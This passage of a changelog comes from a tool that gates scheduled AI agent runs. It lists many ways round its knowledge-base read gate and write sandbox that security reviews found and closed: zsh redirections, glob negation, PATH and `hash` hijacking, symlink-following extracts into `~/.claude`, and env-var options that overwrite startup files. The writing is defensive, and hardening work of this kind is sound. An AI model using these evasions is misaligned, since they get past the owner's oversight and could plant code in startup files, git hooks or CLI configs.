+  program's operands (`sys.argv`, `ARGF`) that reach a note are denied, as is a path that starts in a KB folder.
+  A loop over a list, a dict (its keys, values or items) or a list of tuples of paths is judged by those paths; one
+  over a listing of a folder it spells (`glob.glob("…")`, `Path(…).glob/rglob/iterdir`, `os.walk`, `os.listdir`
+  joined to its folder) by that folder, so a program that lists KB notes and writes each back is an edit (recorded)
+  and one that only reads them is denied. A program that writes to its one operand (`open(sys.argv[1], "w")`)
+  rewrites it in place, as `ruby -i` does. Text through the program's own functions is followed.
+- It fails closed: a program whose text names the KB anywhere the gate doesn't judge as a path (an alias, `exec`,
+  code inside an f-string or a template literal, an escaped literal like `"\x6bnowledge-base"`, a comment) is denied.
+  A Python literal that is only ever text is the exception: a KB name in what the program writes, prints or compares
+  (`s.replace("[[old]]", "[[knowledge-base/x]]")`, a line it inserts) is no read. The gate shows that on Python's own
+  syntax tree, and only for a program that runs nothing, opens no path it builds, uses no lambda, `getattr` or
+  `__builtins__`, and calls nothing through an import outside a short list; a use counts only when every other
+  argument of that call is text too. A literal that reaches any other call (`from subprocess import run`, `zipfile`,
+  `import os as o; o.replace(…)`, `xs.sort(key=o.system)`, `re.sub(…, lambda m: …, s)`) is denied.
+  So is a module (`python3 -m json.tool`), a `-r`/`-l` library or php's `auto_prepend_file` that names a KB file,
+  `sqlite3`'s `readfile()`, and a program built by the shell (`python3 -c "$(…)"`) or piped in from something the
+  gate can't read, when the command names the KB. Otherwise those, and any path a program builds at run time
+  (code in an f-string's `{…}` that opens something included), are recorded as `program_path` and allowed. So is a
+  call the gate's scan doesn't model that may open what it's handed (`io.open_code(x)`, `__builtins__.open(x)`,
+  `netrc.netrc(x)`, `ConfigParser().read(x)`, `xs.sort(key=io.open_code)`): fail closed, recorded.
+  `uv run`, `poetry run`, `pipx run` and kin are read through.
+- A script file an interpreter runs is judged as a file. Scout's own is trusted, allowed and recorded as
+  `program_path:trusted_script`: a file of the plugin (not under its virtualenvs), or a vault copy of one the plugin
+  installs (`knowledge-base/ontology/parser.py`, `scripts/kb-shard-log.py`…), unchanged from the plugin's template or
+  from what bootstrap last rendered, with no module beside it that the plugin didn't put there and the script would
+  import (a name it imports, any standard-library name, `sitecustomize`; any at all when its imports can't be read).
+  It is trusted only run bare (`python3 <script> args`, or under a plain `timeout`, `nice` or `time`, but not
+  `time -o FILE`): not
+  with an interpreter flag (`-i`, `-X`, `-m pdb`), a prefix (`env`, `uv run`), an environment that picks the code
+  Python loads (`PYTHONPATH`, `PYTHONSTARTUP`, `PYTHONUSERBASE`…), anything on stdin, a substitution, or after a step
+  of the same command that may have written it or a module beside it. Run after one of the vault's own scripts in the
+  same command, it is still trusted, and recorded as `program_path:trusted_after_vault_script`. Given a KB note and a
+  path outside the KB (`render.py <note> docs/out.html`, `> docs/out.txt`), it is denied as the copy out it is.
+- A run's own script, outside the vault and the plugin (`python3 /tmp/x.py <note>`, `sh x.sh <note>`), is read and
+  judged as the program it is (as `-c` text would be), with its operands. Only when the gate can't read it (too big,
+  not text, or a step of the same command may have written it first) is a KB note handed to it recorded as
+  `script_kb_operand`, not denied: what the script does with it isn't in the command. The script is recorded as
+  `program_path:run_script`. A program's KB operand it never reads is recorded as `script_kb_operand` too, and one
+  that imports a module is denied when that module could come from a folder the run can write (`PYTHONPATH`, or the
+  current folder unless `-I`/`-P`). `DENY_UNRESOLVED_READS` or `DENY_INTERPRETER_KB_EDITS` denies it. A script in the KB, in
+  the vault, or of the plugin run another way, given a KB note, is denied as before; one in the vault is recorded as
+  `program_path:vault_script`. Each script is recorded once per run while its content stays the same, kept as hashes
+  in the owner's store (`~/.local/state/scout/scout-kb-read-gate-scripts.json`, or `$SCOUT_STATE_DIR` when the hook's
+  environment sets it; runs can't write it, and it is never kept in the vault).
+- What that trust rests on can't be written by a run: bootstrap's record of what it rendered
+  (`.scout-state/last-rendered/`), the vault copies of the plugin's scripts (`action-items/render.py`,
+  `knowledge-base/ontology/__init__.py`; `parser.py` stays the vault's to grow, and isn't trusted once it does), and
+  Python's user site-packages (`~/Library/Python`, `~/.local/lib`), whose `usercustomize.py` and `.pth` files run in
+  every `python3` a run starts.
+- A program that reads a KB note and writes only into the KB (an edit in place, `ruby -i -pe`, `perl -pi -e`
+  included), or that edits KB notes and vault files in place (each file it reads it writes back, and each it writes
+  outside the KB it read), is allowed and recorded as a `kb_read_gate.kb_edit` event:
+  `{"mode", "targets", "non_kb_targets", "unplaced_targets", "prints"}`, counts only, no paths. `non_kb_targets`
+  counts the files outside the KB it rewrote alongside the notes, which may now hold what it read there;
+  `unplaced_targets` is 1 when it also writes a path it builds at run time; `prints` is 1 when it also prints. An
+  edit is judged last: only a program that does nothing else the gate can't account for (no other KB read it doesn't
+  write back, no built path or command, no copy, link, network call or `eval`) is an edit; anything else is judged
+  as the read it is. An empty append to a note doesn't make a read of it an edit, and a write outside the KB never
+  counts as an edit's KB target. `DENY_INTERPRETER_KB_EDITS` in `scout/hooks/kb_read_gate.py`, off
+  for now, denies them all. The variable, literal and pathlib spellings of the same edit are judged the same,
+  `ruby -i`/`perl -pi` over a note and a vault file is an edit too, and so is a program that writes to its operands
+  when every one is a KB note. A program that reads a note and writes outside the KB anything but a file it edits in
+  place is denied as the copy it is: to one of its operands when one is outside the KB, to a path it builds in a
+  folder it spells outside the KB, or only to a path it builds. Listing
+  a KB folder (`os.listdir`, `os.scandir`, `glob`, `Path.iterdir`, `os.walk`, `Dir.glob`, `fs.readdirSync`,
+  `list.files`), there or after a `chdir` into it, is denied as `ls knowledge-base` is; testing a name
+  (`os.path.exists`) is allowed, as `test -e` is.
+- The gate's Python lexer keeps a backslash-escaped quote inside a triple-quoted string (`"""…\""""`): it ended the
+  string one character early, so every string after it was misread.
+- `mv`, `ln` (hard or symbolic) and `link` with a KB source and a target outside the KB are denied in a run, through
+  brace lists and `xargs` input too. A hard link is the note's own file under another name, so no later read of it
+  could be caught.
+- Planting a link into the KB is denied in a run, wherever the link lands: `ln`, `ln -s`, `gln`, `link`, `cp -l`,
+  `cp -s` and `cp -al` whose target is in or above a KB folder (`ln -s ../knowledge-base docs/kb`, `ln -s .. up`,
+  `ln -s ../../Vault x`, `ln -s ../kn* x`, a relative target judged from the link's folder too), and a copy or link
+  of a folder (`cp -R`, `cp -RL`, `rsync -a`/`-rL`, `ditto`, `ln -s DIR`) or an extracted archive that holds such a
+  link. A later `cat docs/kb/a.md` never reaches the gate (the shell pre-filter can't see links), so the planting
+  is what's denied. A folder copy the gate can't look through (past 5,000 entries) is denied, and each folder is looked
+  through once per command. An archive it can't read makes where it lands unknown from the next step of the command
+  on: a read or a copy below it there is denied, and so is a glob that may name it (`cat d*/…`, zsh's `[^e]`,
+  `<1-20>`, `(a|b)` and POSIX classes, a name in another case, and a folder whose own name has glob characters), an
+  `mv` or hard `ln` of anything deeper than its top, a copy or an archive of a folder above it (`cp -R w c`, `tar c
+  w`, `zip -r`), a recursive read of one that follows links or hands on what it finds (`grep -R`, `rg -L`, `find
+  -L`, `du -L`, `ls -RL`, `tree -l`, `find w -exec cp -RL {} …`, `fd -x`), and an interpreter handed a path in or
+  above it (`perl -e 'rename shift, shift' s/t d`). A `grep -r` that follows no link is still allowed. Removing
+  what landed is allowed, and so is an `mv` or `ln` of the folder, an entry at its top or a folder above it, or a
+  symbolic link to anything in it, but where that lands is unknown in turn, so a read through it is denied (`mv
+  s/x.md y.md && cat y.md`, `ln -s s/x y; cat y`, `mv s t; cd t; cat x.md`, `mv w z; cat z/x/y/…`). A symbolic link's
+  relative source is judged from the link's folder as well as the command's. An interpreter's
+  symbolic or hard link calls (Python's `os.symlink`/`os.link`/`Path.symlink_to`, Ruby's `File.symlink`, Node's
+  `fs.symlinkSync`, Perl's `symlink`/`link`, PHP's `symlink`) are judged the same way, the target from the link's
+  folder too, and denied when the gate can't resolve them. The shell pre-filter now also
+  sends `link` and GNU's `gln`, `gcp`, `gmv`, `glink` and `ginstall` to the gate.
+- A process an interpreter starts from an argument list is judged as the command it runs, as the shell's form would
+  be: Python's `subprocess.run([...])` and kin, `os.execv*`/`os.execl*`, `os.spawn*`, `os.posix_spawn*`,
+  `pty.spawn`, `"…".split()` and `shlex.split("…")` (each by its own argument layout), Ruby's
+  `system([cmd, argv0], …)`, Perl's `exec {PROG} LIST`, and Node's `spawnSync`/`execFile`. One built at run time
+  (from variables, joins or its operands) is denied when the command names git, a KB path or a protected file, and
+  recorded as `program_path` otherwise.
+- More of a Python program's text is followed as text, so a program that edits the day's action items or KB notes by
+  plain string handling is allowed or recorded, not denied. Python's own exception classes take text
+  (`raise SystemExit("… " + p)`), a regular expression flag is a plain value (`flags=re.M`), the items, values and
+  keys of a dict of text are text, and `sorted`/`min`/`max` keep text with keywords whose values are text
+  (`reverse=True`; never `key=`). Each counts only while the name is Python's own, not imported or rebound. A tuple
+  assignment of plain values (`a, b = sys.argv[1], sys.argv[2]`) gives each name its value; one the gate can't
+  split (`a, b = f()`) is still a path it builds. A call through a name imported under another
+  (`from io import open as oo`, `from builtins import (open as b)`, `from linecache import getlines as g`) is
+  judged as the call it is, so one that reads a path built at run time is recorded, not missed.
+- The KB read gate's deny for a shell or interpreter read now also says how to check a note's line lengths and the KB's
+  other rules: stage it and run `scripts/scoutctl kb lint --staged`.
+- `scoutctl kb delta --since` takes a date (`2026-12-01`, or with a time) as well as a duration or a commit, and each commit in its output carries its date. A delegate mirror's guide now names `scoutctl inbox propose` for suggesting a change.
+- For any reader but the owner, `kb delta --since` and `query changes --since` (and the MCP `changes` tool) take only a duration, a date or a commit's full 40-character sha that HEAD has: a git revision such as `HEAD^{/text}` could search the subjects of commits the reader can't see. A commit subject that names a note the reader can't see reads "(subject withheld)". `query changes` walks at most 2000 commits and says so (`capped`).
+- `scoutctl mcp serve`: a call no longer hangs behind a stuck one (it is told the server is busy), `changes` labels only the commits it returns, and a proposal's push runs outside the server's lock with about a minute to finish. A push that can't finish returns `pushed: false`; the proposal stays committed in the inbox clone and goes out with the next one.
+- **A delegate mirror's `AGENTS.md` gave `kb delta --since <date>`, which `kb delta` rejects** (`engine/scout/delegate_mirror.py`). It now shows `--since 2d` and says the option takes a duration or a commit.
+- **A busy machine no longer turns a harmless search into a secret read** (`engine/scout/kb/hook_paths.py`). The run gate gives the match of a Glob or Grep pattern against Scout's secrets one second before it fails closed. It measured that second on the wall clock, so when a loaded machine paused the hook for a second, a search of `~/repo` was denied as a read of `~/.scout-secrets`. The second now counts only the hook's own CPU time: the match does no I/O, so a pattern that really takes that long is still refused, and a pause isn't.
+
+### Security
+- **`scoutctl agent-runtime exec` starts another vendor's CLI only inside Scout's write sandbox.** The runners already skip such a run when the sandbox isn't enforced; exec now refuses it too (`sandbox_not_enforced`, exit 3), so no caller can start Antigravity CLI outside it. `--print-argv` still prints, since it starts nothing.
+- **Per-run homes' folders are always private.** Every folder from `~/.scout-agent-homes` down to a template or a run home is made, or tightened if an older engine left it open, to mode 0700, and must be a real folder of the account's own: a link or another account's folder is refused, never followed. Two runs starting together no longer race to make the same folder.
+- **Antigravity CLI runs need an IPv4 network.** Their sandbox denies all outbound IPv6 TCP (a host filter can't tell an IPv4-mapped loopback address from any other), so on an IPv6-only network, NAT64 included, agy can't reach its model.
+- An Antigravity CLI run now runs in a `HOME` of its own, cloned from a template with no conversations in it and removed when the run ends, so it can't read or change the owner's own agy conversations. Its write sandbox carves out only that home's data folder, refuses reads anywhere in the owner's own `~/.gemini` (the IDE's conversations too) and in other runs' homes, and denies loopback TCP for the whole run, however the address is spelled (IPv4-mapped IPv6 included: outbound IPv6 TCP is denied whole), so nothing in it reaches agy's local server. A run that can't get its home is skipped, and so is one where the write sandbox is off, unavailable or in conflict with Claude Code's own: an agy run runs sandboxed or not at all. The per-run homes and their template (`~/.scout-agent-homes`, made private, mode 0700) are protected from every run, and a template or home with a linked folder on the way to what pruning removes is refused, never pruned through the link.
+- A scheduled agy run's command that names `agentapi`, agy's client for its local server, is refused, as one naming an `ANTIGRAVITY_*` variable already was. A Claude run's commands aren't judged for either.
+- Antigravity CLI's sign-in check now reports "not signed in (per-run home)" and never falls back to the owner's own agy login: how a run home signs in is still open, so agy runs stay blocked.
+- **scp and rsync remotes that can name this host are read in every spelling** (`engine/scout/kb/other_reads.py`;
+  security review of #842, F9): a bracketed host (`[::1]:path`, `user@[::1]:path`) and scp's
+  `scp://[user@]host[:port]/path`, which is judged as both `~/path` and `/path`.
+- **A scheduled run's `ditto -x` can't write through a folder symlink into a protected path**
+  (`engine/scout/kb/hook_paths.py`, `engine/scout/kb/live_run.py`, `engine/scout/kb/other_reads.py`). Unlike
+  `unzip`, `tar`, `pax`, `cp -R` and `rsync`, `ditto -x` follows the folder symlinks already in its target: with
+  `S/d` linked to `~/.claude`, an archive member `d/settings.json` landed in `~/.claude`, and the run gate, which
+  judged the target by its path only, allowed it (security review of #842). The gate now walks the target for
+  folder symlinks, follows chains of them, and denies the extract when one resolves to a folder that is, holds or
+  is inside a protected path or a repository's git dir. A target with more than 4096 entries or 64 folder
+  symlinks is denied as too many to check. Since a symlink made earlier in the same command isn't on disk when
+  the gate looks, `ditto -x` is also denied after any step of the same command that could make one (an extract,
+  a copy, `ln`, `mv`, an interpreter, a loop, a program the gate doesn't know), and when it is piped into one;
+  `mkdir -p out && ditto -x -k a.zip out` and `cd out && ditto -x …` still pass. ditto's plain copy and `-c` are
+  judged as before: they don't follow the links.
+- **7z's switches and commands are read in any letter case** (`engine/scout/kb/other_reads.py`,
+  `engine/scout/kb/raw_read.py`). 7-Zip matches a switch's name without regard to ASCII case and lower-cases its
+  command, but the gate knew only `-o`, `-spf` and `-so` in lower case, so `7z x a.7z -O<protected folder>` and
+  `7z x a.7z -SPF -o/tmp/s` were judged as extracts into the folder the command ran in. `-O`, `-SPF`, `-SO`, `-W`
+  and the commands `X`, `E`, `A`, `U`, `D`, `RN` are now read as their lower-case forms, on the read side too
+  (`7z A out.7z <notes>` is a read of those notes).
+- **Three ways round the scheduled-run KB read gate are closed** (found by the security review of #820, round 10;
+  each was open on main too).
+  - **zsh's clobbering redirections** (`engine/scout/kb/live_run.py`). `>! x cat knowledge-base/top.md; cat x` was
+    allowed: the run gate read `>!` as `>` with the target `!`, so `x` became the command and the read went
+    unjudged, and it split `>&|` as a pipe. The same held for `>>!`, `>>|`, `>&!`, `>&|`, `&>!`, `&>>!`, `>>&!` and
+    `1>!`. Both gates now build their redirection regex from one operator table
+    (`engine/scout/kb/shell_syntax.py`, new), so they can't drift again; a file descriptor is one ASCII digit at a
+    word's start, and a compressor's `>! f` counts as its output file.
+  - **A bracket negated with `^`.** `cat k[^x]owledge-base/top.md` was allowed: the shell negates a bracket with
+    `^` as well as `!`, and Python's `fnmatch` and `glob` only with `!`. Where the gate expands or matches a glob
+    (paths, ugrep's include filters, git pathspecs, `${var%pattern}`), a `^` negation is now spelled `!`. A
+    negation nothing closes (`k[^]owledge-base`, zsh's "any one character") and a bracket holding a POSIX class
+    (`kno[[:alpha:]]ledge-base`) are matched as `?`, which matches no less than the shell does. Other zsh glob
+    syntax is not translated.
+  - **`|&` beside a redirection.** `true |& > y cat knowledge-base/top.md` was allowed: the command after `|&`
+    went unjudged when it began with a redirection. `|&` is one operator, and `>&|` is none.
+  - **A relative path through a link already on disk** (`hooks/prefilter.sh`). With `kk -> knowledge-base` in the
+    run's folder, `cat kk/top.md` was denied by the gate but never reached it: the shell pre-filter saw plain words
+    that spell no KB path. A command that names a symbolic link in the folder it runs from, in any letter case and
+    through quotes or backslashes, now goes to Python; with `..` in the command, the folders above count too. A
+    folder with no links starts no new process (the shell tests each of its entries); one with links costs one
+    `grep`. A link further down the tree, or one made and used in the same command, is not seen by this rule
+    (making a link into the KB is the planting rule's to deny).
+- **A scheduled run's command is judged from every folder its shell may be in.** The run gates took each `cd` and `pushd` as having moved, so a command the shell refuses (a folder that isn't there, an option `cd` doesn't take such as `pushd -n /x` or `cd -n /x`, two folders, a stack entry like `pushd +3` that doesn't exist) hid what came next: `cd <a folder in the knowledge base>; cd /nonexistent 2>/dev/null; cat note.md` was read as a file under `/nonexistent`. Now what follows such a command is judged from the folder the shell stayed in as well, for reads and for writes. `popd` and a stack entry (`pushd +1`) are judged from each folder the command was in before. A folder the command surely makes first (`mkdir -p out && cd out`, `cp -R a b; cd b`, the very folder `$(mktemp -d)` makes) counts as entered; a mode, owner or group given to `mkdir` or `install` is no folder made. It doesn't count when the step that makes it may not run (it sits after `&&` or `||`, or inside a branch, a subshell or `$(…)`), or when the step would fail (`mkdir` under a folder the run can't write in, or onto a file, a copy from a source that isn't there, a link to nothing). It also stops counting once the command removes it, or a folder above it, again. A `cd` into a folder the gate can't place (`cd "$(…)"`, an unset variable) is judged from where the shell was as well. So are `popd` with an option, a stack changed by `dirs` or `pushd -n`, zsh's `cd old new`, and `cd -` after `OLDPWD` changes. What follows `cd x &&` is judged only from `x`, since it runs only when the `cd` worked. A command with more than eight such folders to judge from is refused as too complex to check.
+- **A jq program's imports count as reads.** `import "p" as $d;` reads `p.json`, and `import "p" as m;` or `include "p";` reads `p.jq`, looked for in the folder jq runs in, its default folders, each `-L` / `--library-path` folder and the import's own `{search: …}`. A leading `~` in those folders is the run's home, as jq expands it, search folders joined with `+` are joined as jq joins them, a `#` comment hides nothing, and every string in metadata jq works out at run time counts as a search folder. A scheduled run that pulls a knowledge-base file in this way is now denied, whether the program is an argument or a here-document fed to `jq -f /dev/stdin`. A program in a file the gate can't see (`jq -f prog.jq`) is recorded as an unresolved read, and is denied when one of its `-L` folders holds the knowledge base.
+- **A copy program that removes its own sources is judged as `rm` is** (`engine/scout/kb/other_reads.py`,
+  `engine/scout/kb/live_run.py`). A scheduled run's `rm -r .git/hooks` was denied, but `zip -rm`,
+  `rsync --remove-source-files`, `7z a -sdel` and `tar --remove-files` removed the same folder, or a startup
+  file, unjudged (security review of #842). Their sources are now removed paths to the run gate, under the
+  rules `rm`'s operands go through. Where the names aren't in the command (`zip -m -@`, `tar --remove-files -T
+  LIST`, `7z -sdel` with a list file or an include switch) the call is denied. GNU tar's `--add-file=X` is read
+  as the operand it names, for removals and for the knowledge-base read rules.
+- **Options a copy or extract program reads from the environment are judged as options on its command line**
+  (same files). `UNZIP="-d $HOME" unzip -o z.zip`, run from another folder, extracted over the startup files,
+  on the command itself or after an `export`. `UNZIP` and `UNZIPOPT` (unzip), `ZIPOPT` and `ZIP` (zip) and
+  `TAR_OPTIONS` (GNU tar) are now read as the program reads them, and a value the gate can't read (quoted,
+  set by a command, appended to with `+=`, set inside `${UNZIP:=…}` or `${UNZIP::=…}`, or named by any command
+  but `export`, `unset`, `echo` and `printf`, as `read`, `printf -v`, `typeset -T` and `zstyle -s` do) is denied. `RSYNC_PARTIAL_DIR` is judged
+  as `--partial-dir` is: a folder rsync writes below, under the destination when relative. A variable set
+  on `env`, or ahead of `timeout`, `nice` and the other programs that run the next one, counts as one set on the
+  command.
+- **GNU tar's backup of the archive it replaces is a written file** (`engine/scout/kb/other_reads.py`).
+  `tar --backup --suffix=rc -cf ~/.zsh x` renames `~/.zsh` to `~/.zshrc`. That name now goes through the
+  protected-write rules, as the backups `cp`, `mv`, `ln`, `install` and `rsync` make already do; with no suffix
+  given, `SIMPLE_BACKUP_SUFFIX` picks it, so the call is denied.
+- **Scheduled runs can no longer change the GitHub CLI's config or extensions.** `~/.config/gh` (under `$HOME` and the account's home), `$XDG_CONFIG_HOME/gh` and `$GH_CONFIG_DIR`, and the extensions folders `~/.local/share/gh` and `$XDG_DATA_HOME/gh`, are now protected roots: the write gate refuses writes there, and the run sandbox denies them in the kernel. Before, a run could `gh alias set --shell …`, edit `config.yml` / `hosts.yml`, or replace an installed extension, and the owner's next `gh` would run it. `~/.config`, `~/.local/share`, `$XDG_CONFIG_HOME` and `$XDG_DATA_HOME` are protected by name too, so a run can't make a missing one a link to a folder of its own (this also closes that route to `~/.config/git`). The variables count as set in the scheduled runs' own environment, not the owner's interactive shell. A run's `gh` still reads its config as before, and `gh` writes nothing there in read-only use (its update checks and device id go to `~/.local/state/gh`), so a run's `gh pr list` or `gh api` works unchanged. If a future `gh` migrates its config on first use and a run's `gh` is the first call after the upgrade, that call may fail until the owner's own `gh` has migrated it.
+- The KB read gate now judges where a scheduled run's shell finds a program after the command changes PATH, zsh's `path` or the command table. Before, `export PATH="$PWD/tmp:$PATH"; evil.sh`, `PATH=tmp:$PATH evil.sh`, `path=(tmp $path); evil.sh` and `hash ls=/tmp/evil; ls` ran a file the run wrote, by a bare name the gate never read or recorded. Now a command word without a slash is refused when the changed PATH puts a folder the run can write, a relative or empty entry, or a folder the gate can't work out before the folder that holds the program, or when `hash` or `commands[…]` points the word at such a file. A change that only reorders the run's own PATH folders, adds system folders, or adds a folder after `$PATH` (for a program the old PATH already has) is allowed as before, and so are builtins, the command's own functions and programs called by a path. An empty PATH entry (the folder the command runs in) now also refuses a git call. zsh's `emulate … -c '<code>'` runs its code, so the code is judged as a command, like `eval`. The shell prefilter sends any mention of `PATH`, `path`, `hash`, `rehash`, `emulate` or `commands[` to the gate.
+- The same gate refuses a bare command word after a PATH change made through arithmetic or the command table in spellings it can't read:
+  - a spaced `PATH =` anywhere but a plain `echo`'s argument (a substring's offset `${x: PATH = 1}`, zsh's `${(l: PATH = 1 :)x}`, `repeat`, `break`, `shift`, zsh's `printf %d`);
+  - a value holding an `=` in a command that also reads some value as arithmetic (`typeset -i x; x='PATH = 1'`, `x='PATH =1'; (( x ))`, `[[ 1 -eq x ]]`);
+  - a `commands[…]` or `hash` key built as the command runs, or given a subscript flag;
+  - zsh's `set -A` with a built name;
+  - an `env -S` value that hides `-P`.
+- The gate now reads a value bound for arithmetic from the shell's own words, quotes taken off and pieces joined (`x='PA'TH=1`), with array elements, `for` items and `${x:=…}` too. It refuses a bare command word when such a value could spell a PATH assignment, alone or beside another value's piece. It also refuses one when a value it can't read reaches arithmetic: `$'…'`, `read`, `printf -v`, `mapfile`, or a command's output other than a number such as `wc -l < f`, `date +%s` or the line numbers of `grep -n PAT FILE | cut -d: -f1`. A command's output, a positional parameter (`$1`, `$@`), a name `read` or `getopts` sets, or a name built as the command runs (`x$v`) read straight as arithmetic is refused too; `wc` with a file argument, `date +%Z` and a commit id don't count as numbers, and neither does a program the command redefines as a function or alias, or any program once it sources a file or aliases, loads or remaps a name. Text the shell doesn't run as shell no longer counts: a here-document's body (but for the expansions an unquoted one runs), a program handed to `python3 -`, `-c` or `<<<`, and a quoted message such as `git commit -m "PATH = x"`. Nested brackets (`$[ x[1], PATH = 1 ]`) and zsh's `print -f` and `print -C` are read as arithmetic, and `set -o NAME -A …` no longer hides the array's name.
+- **A scheduled run can't make a delegate read as the owner** (`engine/scout/kb/delegate_trust.py`). `profile: owner` sits in `scout-config.yaml`, which a run can edit and commit, so on its own it grants nothing: the delegate also needs the owner's grant, kept in the owner store under `~/.local/state/scout/` and written only by `scoutctl delegate trust <id>` from an owner session (the command, and the run gate, refuse it in a run). Live reads (`scoutctl query`, `scoutctl mcp serve`) and the delegate mirror both check the grant on every call. Without it the delegate reads as a plain one, and `scoutctl query info` and the `mcp serve` startup log warn: `profile: owner in config, but not trusted`.
+- **Delegate profiles and `never:` globs stay on your computer** (`engine/scout/repo_sync.py`, `engine/scout/delegate_mirror.py`). The `privacy-policy.json` that goes to Agnes now leaves the `delegates` block out, and the one in a delegate's mirror names only that delegate and its `include_private`; a mirror plan that may not carry the config no longer takes the live policy whole.
+- **A delegate id written twice under `privacy.delegates` is dropped, with a warning** (`engine/scout/kb/privacy.py`): YAML keeps the last of a repeated key, so `duet: {}` followed by `duet: {profile: owner}` widened silently. A repeated key elsewhere in the `privacy:` block warns too.
+- **A Gemini CLI run can't read or change the `.env` files Gemini CLI loads** (the vault's, every folder
+  above it, `~/.gemini/.env` and `~/.env`), through its file tools or a shell command that names one. Such a
+  file could point the next run at another endpoint.
+- **A scheduled run's write is judged through the programs that run it** (`engine/scout/kb/live_run.py`). The
+  write judge stripped only bare modifiers (`sudo`, `nice`, `xargs`, …) before the program it judged, so a write
+  behind `env`, `nohup`, a launcher (`timeout 5`, `stdbuf -o0`, `caffeinate`, `arch`, `sandbox-exec`,
+  `parallel`), a modifier's own options (in `nice -n 5 tee .git/config`, `-n` was taken as the program) or
+  `find -exec` reached `.git/hooks`, `.git/config` or the shell's startup files unjudged (security review of
+  #842, F11). The judge now walks past each of them with its options and their values, the way the read gate
+  does, and past `doas`, `taskpolicy`, `chrt`, `flock`, `watch`, macOS's `lockf` and Homebrew's `genv`, `gnice`,
+  `gxargs` and `gtime` too, a GNU runner's long options by any unique prefix as getopt reads them (`timeout --sig
+  KILL 5`, `genv --chd=DIR`; an unknown one fails closed): `env -C DIR` (and `sudo -D`, `parallel --wd`) moves
+  the folder a relative path lands in, `env -S '…'` (with BSD env's `\_` as a space, its words env's options
+  again) and `flock -c '…'` are judged as the command in their string, and a runner's own output file (`time -o`,
+  `parallel --joblog`, below `--results`) is a write, as is each file `sudo -e` edits. Each command a wrapper runs
+  is then judged in full, as a command of its own in the folder it runs in, so `env -C ~ sh -c '…'` and `find …
+  -exec awk 'BEGIN{system(…)}' ';'` are judged as their bare forms are, and a shell's `-c` program has the words
+  after it as its `$0`, `$1`… (`sh -c 'cp x "$1"' _ ~/.zshrc`, also on its own). Runner options are read
+  getopt-style everywhere the run gate looks for a command word, so `sudo -uroot cmd` no
+  longer takes `cmd` as an option's value, a bundle is each of its letters (`xargs -0n1` is `-0` and `-n 1`),
+  and xargs's `-i`, `-e` and `-l` take only an attached value.
+- **A find's `{}` is each file it matches** (`engine/scout/kb/live_run.py`, `engine/scout/kb/hook_paths.py`).
+  `find`'s and `fd`'s commands are judged each up to its `;` (macOS find ends one at any word that starts with
+  `;`) or `{} +`, read strictly. A command's `{}` stands for each path the find matches, and `-delete` removes
+  each: the gate walks each starting point as find would (its `-maxdepth`, `-mindepth`, `-name`, `-iname`,
+  `-path` and `-L`; bfs's starting points anywhere, `-rm` and `-exclude`), and judges each match, or the folder
+  holding it for `-execdir` (where `{}` is `./NAME`, and a linked folder is where the link leads, so `..`
+  climbs from there), at any depth, against the protected paths and any repository's `.git`. A removal is
+  judged as `rm` is: any repository's git dir, its hooks or its config, not git's housekeeping files
+  (`index.lock`, `objects/`) nor a whole repository. A pattern fnmatch reads otherwise matches anything, and a
+  test's variables, and an action's (`a=-delete; find x $a`), are put in; a word the gate can't read
+  (`$(echo -delete)`) is judged as a starting point and as a removal of what the others match. Past a starting point too big to walk in time, or not there yet, the gate judges only
+  the protected paths under it that the find's tests could reach (by a path part its `-name` or `-iname`
+  fits, or a protected folder whose contents a name test could match; a test it can't read counts as one
+  that could), and denies with that path's reason, so `find "$TMPDIR" -name 'x-*.json' -delete` passes beside
+  a repository's `.git`; a removal whose names can be a git dir's, its hooks' or its config's is denied there,
+  since where the repositories are is unknown. `find -fprint`, `-fprintf` and `-fls` write their file.
+- **xargs and parallel are judged with what they are given** (`engine/scout/kb/live_run.py`): the words an
+  `echo` or `printf` before them prints, a path below each folder a lister before them prints, or, from
+  anything else (`-a FILE`, `::::`), a path the gate can't resolve, so `echo ~/.zshrc | xargs cp /tmp/x` is
+  denied, while a copy's literal destination still holds `ls notes | xargs -I{} cp notes/{} /tmp/n/`. Input is
+  cut as xargs cuts it: at blanks, with its own quotes and backslashes taken off (an unclosed quote fails
+  closed); `-I` a whole line, with its blanks dropped at the start and at both ends; `-0` at NULs, which
+  `printf` keeps. Input the gate can't read run as a command, or as a `mv -t DIR` or `rsync
+  --remove-source-files` source it takes away, fails closed. parallel's `:::` arguments go into its `{}` (and
+  each `--colsep` column), a one-word command is a command line, `--tmpdir` is a folder it writes below, its
+  long options are read by unique prefix (`--wor`), and with no command each argument is a command.
+- **A shell script's arguments follow its `shift` and `set`** (`engine/scout/kb/live_run.py`): `sh -c '…' _ A
+  B` is judged once for each number of arguments a `shift` may drop, and `sh -s A <<< '…'` gets its arguments
+  too; a script that sets its own (`set -- …`), or uses them in a form the gate can't fill (`$@[1]`, `$#` in an
+  `eval`), fails closed. `set -e`, `set +e` and `set -o pipefail` set options, not arguments.
+- **Round 3 of #855's review** (`engine/scout/kb/live_run.py`, `engine/scout/hooks/kb_read_gate.py`). A `set`
+  given any word past its options sets the script's arguments (`set -e -- "$2"`, `set -o errexit -- x`), and
+  `shift` and `set` are found with their quotes gone (`sh""ift`, `s\hift`); a function's `$1` is its call's. A
+  shell that runs its stdin gets its arguments past `--rcfile`/`--init-file` and their values, and as `sh
+  /dev/stdin A`. zsh's `echo` reads backslash escapes with no `-e`, so its text is judged as written and with
+  them read, for xargs, a shell fed from it, and the read gate (`echo 'knowledge-bas\x65/a.md' | xargs cat`).
+  xargs input is cut at any blank or NUL, and also read loosely (a backslash-newline joins its lines); each
+  reading is a command of its own; where it is cut into several commands (`-n`, `-L`, `-E`, `-s`; parallel's
+  `-N`, `-X`, `-m`) any argument may be the last. `find … -exec … {} +` is judged given every match, so one can
+  be `cp`'s destination. A removal takes any repository's git dir, hooks or config by any spelling (`R/.git/`,
+  `R/.git//hooks`), each glob match (`R/.g*`) and each brace word (`R/{.git,src}`), and `rsync
+  --remove-source-files` from a folder takes all below it. parallel combines its `:::` lists, reads `-C` as
+  `--colsep`, runs what `--pipe` feeds a shell, puts what the gate can't work out for any replacement string but
+  `{}` and `{N}` (`{.}`, `{//}`, `{=…=}`, `--plus`'s, `--rpl`'s), takes `--replace R` and `-i R`, and `sem` is
+  `parallel --semaphore`. An `-execdir` command's `cd ..` or `$PWD` climbs from where its folder's link leads.
+  `printf 'a\0' | xargs -0 cat` no longer fails closed on the NUL, and `find R -delete` with nothing to narrow it
+  is judged as `rm -rf R` is.
